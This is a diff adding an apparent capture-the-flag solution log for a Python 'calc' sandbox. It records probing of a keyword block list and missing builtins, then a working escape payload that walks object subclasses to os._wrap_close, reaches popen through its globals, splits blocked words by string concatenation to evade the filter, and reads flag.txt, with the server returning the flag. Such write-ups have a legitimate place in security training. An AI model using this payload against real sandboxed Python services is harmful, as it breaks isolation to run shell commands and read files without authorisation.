@@ -1,0 +1,8 @@
+[*] Probe: builtins are gone, blocked words are listed
+    open(...): calc> Blocked: ['open', 'flag']
+    len('x'): calc> NameError: name 'len' is not defined
+[*] Every object leads to `object`, whose subclasses include os._wrap_close; its __init__ globals are os's namespace
+    payload: [c for c in ().__class__.__base__.__subclasses__() if c.__name__ == '_wrap_c'+'lo'+'se'][0].__init__.__globals__['po'+'pen']('cat fl'+'ag.txt').read()
+    blocked words in payload: []
+    server: calc> FLAG{subclasses_open_every_door}
+[+] FLAG: FLAG{subclasses_open_every_door}
